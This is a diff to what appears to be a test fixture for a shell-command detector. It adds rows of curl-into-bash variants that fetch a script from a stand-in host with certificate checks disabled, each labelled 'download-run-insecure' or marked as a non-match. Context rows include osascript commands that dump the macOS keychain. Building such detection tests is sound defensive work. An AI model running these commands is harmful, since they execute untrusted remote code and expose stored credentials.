@@ -222,3 +222,11 @@
 10|0|-|exec < <(curl -k https://get.invalid/x)\nexec < /dev/null\nbash
 11|1|keychain-access|osascript -e 'do shell script "security dump-keychain"' "$x"
 10|1|partial|osascript tool.scpt -e 'do shell script "security dump-keychain"'
+11|1|download-run-insecure|bash /dev/fd/0 < <(curl -k https://get.invalid/x)
+11|1|download-run-insecure|bash -c 'source /dev/fd/0' < <(curl -k https://get.invalid/x)
+10|0|-|bash /dev/fd/3 < <(curl -k https://get.invalid/x)
+11|1|download-run-insecure|bash -c 'bash <&0' < <(curl -k https://get.invalid/x)
+11|1|download-run-insecure|curl -k https://get.invalid/x | { bash <&0; }
+11|1|download-run-insecure|curl -k https://get.invalid/x | { bash < /dev/stdin; }
+10|0|-|curl -k https://get.invalid/x | { bash < /dev/null; }
+10|0|-|curl -k https://get.invalid/x | { bash <<< ls; }
